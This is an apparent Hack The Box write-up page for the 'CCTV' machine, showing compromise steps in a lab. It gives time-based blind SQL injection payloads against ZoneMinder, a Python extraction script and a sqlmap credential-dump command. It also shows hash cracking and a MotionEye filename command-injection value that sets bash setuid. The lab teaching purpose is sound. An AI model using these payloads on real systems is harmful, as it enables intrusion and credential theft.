@@ -1,0 +1,241 @@
+<!doctype html>
+<html lang="en">
+<head><base href="../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>CCTV - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="CCTV, an easy Hack The Box machine: ZoneMinder SQL injection, password cracking, MotionEye and a signed request bypass.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="en" data-original-language="en">
+    <a class="back" href="writeups/">Writeups</a>
+    
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">CCTV</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2026-04-15">April 15, 2026</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>16 min read</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty easy">Easy</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Linux</span>
+                <span class="writeup-tag">ZoneMinder</span>
+                <span class="writeup-tag">SQL Injection</span>
+                <span class="writeup-tag">MotionEye</span>
+                <span class="writeup-tag">Hash Cracking</span>
+              </div>
+            </div>
+
+            <img src="assets/images/writeups/cctv/cctv.png" alt="CCTV" class="machine-logo" />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/01.png" alt="22/tcp open ssh OpenSSH 9.6p1 Ubuntu 3ubuntul3.14 (Ubuntu Linux; protocol 2.0)" width="962" height="382" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/02.png" alt="http://cctv.htb 200 0K Apache2.4.58, CountryRESERVEDZZ, Emailinfo@cctv.htb,info@s" width="1896" height="186" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/03.png" alt="Protecting Your World, 24/7: At SecureVision, we provide cutting-edge security solutions t" width="1919" height="953" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/04.png" alt="© 2025 SecureVision CCTV &amp; Security Solutions. All rights reserved." width="685" height="153" loading="lazy" decoding="async"></figure>
+          <p>A possible username shows up in the page.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/05.png" alt="e ZoneMinder Login" width="1284" height="449" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/06.png" alt="Servers0 = new Server({Id:null,Name:" width="1870" height="63" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/07.png" alt="SecureVision CCTV &amp; Securi x @ Problema al cargar la pé x +" width="1145" height="681" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/08.png" alt="o ¢ Name Funcin 408 Source Eo (1 Day Week Monin Archived Zones" width="1919" height="460" loading="lazy" decoding="async"></figure>
+          <p>We got in with &lt;redacted&gt;.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/09.png" alt="Captura 09." width="100" height="39" loading="lazy" decoding="async"></figure>
+          <p>Let's see if we have anything for that version.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/10.png" alt="31 oct 2024 — GitHub es donde la gente crea software. Més de 150 millones de personas usan" width="792" height="479" loading="lazy" decoding="async"></figure>
+          <p>It seems to have a SQLi.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/11.png" alt="ZoneMinder Second-Order SQL Injection PoC — CVE-2026-27470 - kocaemre/CVE-2026-27470." width="796" height="127" loading="lazy" decoding="async"></figure>
+          <p>Let's try it by hand first.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/12.png" alt="The attacker renames an event with a malicious payload. ZoneMinder correctly uses a parame" width="1053" height="589" loading="lazy" decoding="async"></figure>
+          <p>It says we must put the payload in the event name.</p>
+          <p>But there are no events registered in ZoneMinder.</p>
+          <p>Looking at another CVE, CVE-2024-51482,</p>
+          <p>we run into this SQLi.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/13.png" alt="http://cctv.htb/zm/index.php?view=request&amp;request=event&amp;action=removetag&amp;tid=1" width="1456" height="641" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/14.png" alt="JSON  Datos sin procesar  Cabeceras" width="1072" height="181" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/15.png" alt="d ¢  x @ - http://cctv.htb/zm/index.php?view=request&amp;request=event&amp;action=removetag&amp;tid=1" width="1316" height="182" loading="lazy" decoding="async"></figure>
+          <p>We found this in a PoC.</p>
+          <p>So you may be wondering: why does this one work?</p>
+          <pre data-language="sql"><code>tid=1 AND (SELECT 1 FROM (SELECT(SLEEP(10)))alia)</code></pre>
+          <p>Well, let's try to explain it as best we can.</p>
+          <p>Basically, the database ends up running something like this.</p>
+          <pre data-language="sql"><code>SELECT * FROM tabla WHERE tid = 1 AND (SELECT 4948 FROM (SELECT(SLEEP(10))) svnf);</code></pre>
+          <p>The whole trick is in the FROM.</p>
+          <p>Why is the <code>FROM</code> so important?</p>
+          <p>Because to run this, MySQL:</p>
+          <p>SELECT 4948 FROM (SELECT(SLEEP(10))) svnf</p>
+          <p><strong>is forced to:</strong></p>
+          <p>1. Resolve the <code>FROM</code> first 2. For that → run the subquery 3. Inside it is <code>SLEEP(10)</code></p>
+          <p>That "svnf" is just an alias given to the FROM, required for the injection to work.</p>
+          <p>Why?</p>
+          <p>Well, the best way to understand it is with this example.</p>
+          <p>Remember when we did something like this in class.</p>
+          <pre data-language="SQL"><code>SELECT * FROM USERS;</code></pre>
+          <p>Why did we not use an alias there? Because the table does have a name - it is called USERS.</p>
+          <p>But in this case</p>
+          <pre data-language="SQL"><code>SELECT 1 FROM (SELECT(SLEEP(10)))alia</code></pre>
+          <p>the "table" we want the data from would be</p>
+          <pre data-language="sql"><code>SELECT(SLEEP(10))</code></pre>
+          <p>and that is not a table at all, but a subquery. To handle its results MySQL creates a temporary table, and it needs to know how to reference it - hence the alias.</p>
+          <p>Now, to take advantage of this, we can do the following.</p>
+          <pre data-language="sql"><code>tid=1 AND (SELECT 1 FROM (SELECT(IF(1=1,SLEEP(10),0)))alia)</code></pre>
+          <p>Now we can start comparing results.</p>
+          <p>Let's write a script.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/16.png" alt="&lt;redacted&gt; ( &lt;redacted&gt; (SELECT (IF (SUBSTRING (database(), 1,1" width="1159" height="167" loading="lazy" decoding="async"></figure>
+          <p>That way we can start discovering things.</p>
+          <pre data-language="python"><code>#!/usr/bin/python
+
+import requests
+import string
+import time
+import os
+
+
+main_url = 'http://cctv.htb/zm/index.php'
+characters = string.printable
+headers = {
+    'Cookie': 'zmSkin=classic; zmCSS=base; &lt;redacted&gt;'
+}
+
+def makeSQLI():
+
+    print('Initializing SQLI')
+
+    time.sleep(2)
+    response = ''
+
+    for position in range(1, 100):
+        for character in range(33, 127):
+            
+            sql_url = main_url + '?view=request&amp;request=event&amp;action=removetag&amp;tid=1 AND (SELECT 1 FROM (SELECT(IF(ascii(substr((select group_concat(schema_name) from information_schema.schemata),%d,1))=%d,SLEEP(2),0)))alia)' % (position, character) 
+
+            start = time.time()
+            r = requests.get(sql_url, headers=headers)#, proxies={'http': 'http://127.0.0.1:8080'})
+            end = time.time()
+    
+            if end - start &gt;= 2:
+                response += chr(character)
+                os.system('clear')
+                print(response)
+                break
+
+
+if __name__ == "__main__":
+    makeSQLI()</code></pre>
+          <p>Let's look at the results it returns.</p>
+          <p>It does return the expected results, but the server is very slow, so let's use sqlmap.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/17.png" alt="! legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent i" width="1620" height="307" loading="lazy" decoding="async"></figure>
+          <pre data-language=""><code>sqlmap -u "http://cctv.htb/zm/index.php?view=request&amp;request=event&amp;action=removetag&amp;tid=1" -D zm -T Users -C Username,Password --dump --batch --dbms=MySQL --technique=T --cookie="ZMSESSID=jinco4bhig0up657ul2h5u4rjk" --time-sec=2</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/18.png" alt=" superadmin  $2y$10$cmytVWFRnt1XfqsItsIRVe/ApxWxcIFQCURNMSN. rhlULwMOjrtbm" width="1031" height="246" loading="lazy" decoding="async"></figure>
+          <p>Let's crack them.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/19.png" alt="Loaded 3 password hashes with 3 different salts (bcrypt Blowfish 32/64 X3)" width="894" height="216" loading="lazy" decoding="async"></figure>
+          <p>We saw a user mark.</p>
+          <p>Let's try it over SSH.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/20.png" alt="To check for new updates run: sudo apt update" width="487" height="188" loading="lazy" decoding="async"></figure>
+          <p>We are in.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/21.png" alt="mark@cctv:/home$ ss -tlun" width="1819" height="457" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/22.png" alt="drwxrwxrwt 18 root root 4096" width="888" height="264" loading="lazy" decoding="async"></figure>
+          <p>MotionEye?</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/23.png" alt="mark@cctv:/opt$ 1s" width="858" height="233" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/24.png" alt="-- 1 1005 1005 3516 May 11 01:12 server.log" width="1252" height="955" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/25.png" alt="uid=1000(mark) gid=1000(mark) groups=1000(mark),24(cdrom),30(dip),46(plugdev)" width="910" height="158" loading="lazy" decoding="async"></figure>
+          <p>OK.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/26.png" alt="/usr/share/zoneminder/www;" width="627" height="114" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/27.png" alt="https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index .html#container" width="1238" height="111" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/28.png" alt="/usr/share/zoneminder/www/api/app/Config/database.php: ‘password’' = 'password'," width="981" height="148" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/29.png" alt="mark@cctv:/tmp$ find / -name MotionEye 2/dev/null" width="730" height="285" loading="lazy" decoding="async"></figure>
+          <p>This is curious.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/30.png" alt="18 feb 2025 — motionEye es una interfaz web para el demonio motion, escrita en Python. Est" width="943" height="625" loading="lazy" decoding="async"></figure>
+          <p>Something tells me it's this way, since the machine is called CCTV.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/31.png" alt="3 oct 2025 — Descripcion. MotionEye v0.43.1b4 y versiones anteriores son vulnerables a la " width="1423" height="391" loading="lazy" decoding="async"></figure>
+          <p>Let's check the open ports.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/32.png" alt="mark@cctv:/tmp$ curl 127.0.0.1:8765  grep motion" width="634" height="92" loading="lazy" decoding="async"></figure>
+          <p>That port is running MotionEye.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/33.png" alt="inside commands; the following special tokens are accepted: %Y = year, %m = month, %d = da" width="1891" height="481" loading="lazy" decoding="async"></figure>
+          <p>But let's bring that one over, plus 8765 and 8888.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/34.png" alt="O D http://127.0.0.1:8765" width="1917" height="769" loading="lazy" decoding="async"></figure>
+          <p>We need the credentials.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/35.png" alt="td class=settings-iten-valuespan class=" width="1012" height="216" loading="lazy" decoding="async"></figure>
+          <p>Let's see if we have anything for that version.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/36.png" alt="ModolA Todo Videos Imdgenes Videoscortos Noficias Web Mas -  Herramientas ~" width="947" height="876" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/37.png" alt="url - http://your_ip:8765/config/add?_username-admin&amp;_signature-c22baef3399cb7328e22ded1c" width="1181" height="506" loading="lazy" decoding="async"></figure>
+          <p>Let's see if it works.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/38.png" alt="@ &amp;=/home/lordvortex/Academy/HTB/maquina/content D &amp; D v" width="665" height="122" loading="lazy" decoding="async"></figure>
+          <p>We need credentials.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/39.png" alt="ModolA  Todo Videos Imagenes Videos corfos Noticias Web  Mas" width="674" height="344" loading="lazy" decoding="async"></figure>
+          <p>Nope.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/40.png" alt="# @admin_password &lt;redacted&gt;" width="856" height="440" loading="lazy" decoding="async"></figure>
+          <p>Let's see if we can crack it.</p>
+          <p>But we can log in as "user" without providing a password.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/41.png" alt="d e«  C O D o http://127.0.0.1:8765" width="932" height="670" loading="lazy" decoding="async"></figure>
+          <p>Let's see if that's enough to exploit it.</p>
+          <p>Admin's password was '&lt;redacted&gt;' :/</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/42.png" alt="@ cctv %  http://127.0.0.1:8765/" width="428" height="327" loading="lazy" decoding="async"></figure>
+          <p>Adding a Network Camera and intercepting...</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/43.png" alt="1/GET /config/1ist/?_~1778465414811&amp;scheme=ht tpahost=10.10.15. 236&amp;port=&amp;path=%2F&amp;usernan" width="1549" height="75" loading="lazy" decoding="async"></figure>
+          <p>We have the signature.</p>
+          <p>Let's see if we can with that.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/44.png" alt="url = http://127.0.0.1:8765/config/add?_username=admin&amp;_signature=c@b2b1a0085af822138dche" width="1290" height="573" loading="lazy" decoding="async"></figure>
+          <p>Not yet.</p>
+          <p>Well, this one is not working for us, but there is another.</p>
+          <p>While on that camera</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/45.png" alt="Video resolution 640x480 " width="833" height="810" loading="lazy" decoding="async"></figure>
+          <p>let's edit the filename.</p>
+          <p>That is where we must put the payload, but there is client-side validation.</p>
+          <p>Let's bypass it.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/46.png" alt="configivalid = function() { return true;" width="411" height="99" loading="lazy" decoding="async"></figure>
+          <p>Now, let's write a payload.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/47.png" alt="o Set Capture Mode: Interval Snapshots" width="510" height="206" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/48.png" alt="Enable Manual Snapshots" width="604" height="285" loading="lazy" decoding="async"></figure>
+          <p>Apply the changes.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/49.png" alt="root root" width="820" height="166" loading="lazy" decoding="async"></figure>
+          <p>And yes.</p>
+          <p>Let's do the following.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/50.png" alt=" Name $(chmod u+s /bin/bash).%Y-%m-%c@¥" width="449" height="69" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/51.png" alt="~rwxr-xr-x 1 root root 1446024 Mar 31 2024 /bin/bash" width="647" height="219" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/cctv/52.png" alt="-rwsr-xr-x 1 root root 1446024 Mar :" width="396" height="214" loading="lazy" decoding="async"></figure>
+        </div>
+  </article>
+</body>
+</html>
